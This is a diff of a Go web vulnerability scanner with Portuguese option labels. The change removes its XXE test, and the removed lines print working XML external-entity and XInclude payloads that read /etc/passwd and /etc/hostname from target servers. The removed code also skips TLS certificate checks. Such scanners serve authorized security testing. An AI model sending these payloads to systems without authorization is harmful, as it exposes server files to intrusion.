@@ -56,7 +56,6 @@ const (
 	VULN_CMDI           = 9
 	VULN_NOSQLI         = 10
 	VULN_PROTO_POLL     = 11
-	VULN_XXE            = 12
 )
 
 var defaultFuzzParams = []string{
@@ -98,7 +97,7 @@ func init() {
 	flag.IntVar(&timeoutSec, "timeout", 8, "Timeout")
 	flag.IntVar(&paramCount, "params", 70, "Parâmetros por endpoint (0=todos)")
 	flag.IntVar(&mode, "mode", 0, "Modo de extração")
-	flag.StringVar(&vulnTypes, "vulns", "1,2,3,4,5,6,7,8,9,10,11,12", "Tipos de vulnerabilidade")
+	flag.StringVar(&vulnTypes, "vulns", "1,2,3,4,5,6,7,8,9,10,11", "Tipos de vulnerabilidade")
 	flag.StringVar(&payload, "p", "FUZZ", "Payload")
 	flag.IntVar(&requestsPerSec, "rps", 0, "Requests por segundo")
 	flag.IntVar(&maxIdleConns, "max-idle", 100, "Conexões idle")
@@ -1468,122 +1467,11 @@ func testProtoPollution(baseURL string, params []string) []string {
 	return results
 }
 
-// testXXE sends XML payloads via POST with Content-Type: application/xml.
-// Checks for /etc/passwd content or error messages indicating XML parsing.
-func testXXE(baseURL string, params []string) []string {
-	var results []string
-
-	xxePayloads := []struct {
-		body  string
-		label string
-		match string
-	}{
-		{
-			`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root><data>&xxe;</data></root>`,
-			"file-entity",
-			"root:x:0:0",
-		},
-		{
-			`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><root><data>&xxe;</data></root>`,
-			"hostname-entity",
-			"",
-		},
-		{
-			`<?xml version="1.0"?><!DOCTYPE foo [<!ELEMENT foo ANY><!ENTITY xxe "efxtech-xxe-confirmed">]><root>&xxe;</root>`,
-			"internal-entity",
-			"efxtech-xxe-confirmed",
-		},
-	}
-
-	for _, xxe := range xxePayloads {
-		// Try POST to base URL with XML content-type
-		client := &http.Client{
-			Timeout: time.Duration(timeoutSec) * time.Second,
-			Transport: &http.Transport{
-				TLSClientConfig: &tls.Config{InsecureSkipVerify: true},
-			},
-			CheckRedirect: func(req *http.Request, via []*http.Request) error {
-				return http.ErrUseLastResponse
-			},
-		}
-
-		req, err := http.NewRequest("POST", baseURL, strings.NewReader(xxe.body))
-		if err != nil {
-			continue
-		}
-		req.Header.Set("Content-Type", "application/xml")
-		req.Header.Set("User-Agent", userAgent)
-
-		resp, err := client.Do(req)
-		if err != nil {
-			continue
-		}
-
-		bodyBytes, _ := io.ReadAll(io.LimitReader(resp.Body, 50000))
-		resp.Body.Close()
-		body := string(bodyBytes)
-		bodyLower := strings.ToLower(body)
-
-		// Check for entity expansion
-		if xxe.match != "" && strings.Contains(bodyLower, strings.ToLower(xxe.match)) {
-			results = append(results, formatVuln("XXE", "POST", baseURL,
-				fmt.Sprintf("technique=%s match=%q status=%d", xxe.label, xxe.match, resp.StatusCode)))
-			return results
-		}
-
-		// Check for XML parsing errors (indicates XML parser is processing our input)
-		xmlErrors := []string{
-			"xmlparseerror", "xml parsing error", "saxparseexception",
-			"entity", "doctype", "dtd", "<!entity",
-			"org.xml.sax", "javax.xml", "lxml.etree",
-			"simplexml", "domparser", "xmlreader",
-		}
-		for _, pattern := range xmlErrors {
-			if strings.Contains(bodyLower, pattern) {
-				// XML parser engaged but entity blocked — note as lead, not full vuln
-				// Only report if it's a real parser error, not generic error page
-				if resp.StatusCode >= 400 && resp.StatusCode != 404 && resp.StatusCode != 405 {
-					results = append(results, formatVuln("XXE-Lead", "POST", baseURL,
-						fmt.Sprintf("technique=%s xml_parser_engaged=%q status=%d (entity may be blocked, try OOB)",
-							xxe.label, pattern, resp.StatusCode)))
-					return results
-				}
-				break
-			}
-		}
-	}
-
-	// Also try each param as XML injection point (GET with XML-ish values)
-	for _, param := range params {
-		xmlPayload := url.QueryEscape(`<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>`)
-		testURL := montarURLRaw(baseURL, []string{param}, xmlPayload)
-		if testURL == "" {
-			continue
-		}
-
-		_, body, _, err := fetchFullResponse("GET", testURL, "")
-		if err != nil {
-			continue
-		}
-
-		if strings.Contains(strings.ToLower(body), "root:x:0:0") {
-			results = append(results, formatVuln("XXE-XInclude", "GET", testURL,
-				fmt.Sprintf("param=%s — XInclude resolved /etc/passwd", param)))
-			return results
-		}
-	}
-
-	if len(results) == 0 && !onlyPOC {
-		results = append(results, formatNotVuln("XXE", "POST", baseURL))
-	}
-
-	return results
-}
 
 func parseVulnTypes() map[int]bool {
 	selected := make(map[int]bool)
 	if vulnTypes == "" {
-		for i := 1; i <= 12; i++ {
+		for i := 1; i <= 11; i++ {
 			selected[i] = true
 		}
 		return selected
@@ -1710,11 +1598,6 @@ func processURL(rawURL string, selectedVulns map[int]bool) {
 		}
 	}
 
-	if selectedVulns[VULN_XXE] {
-		for _, res := range testXXE(rawURL, selectedParams) {
-			fmt.Println(res)
-		}
-	}
 }
 
 func main() {
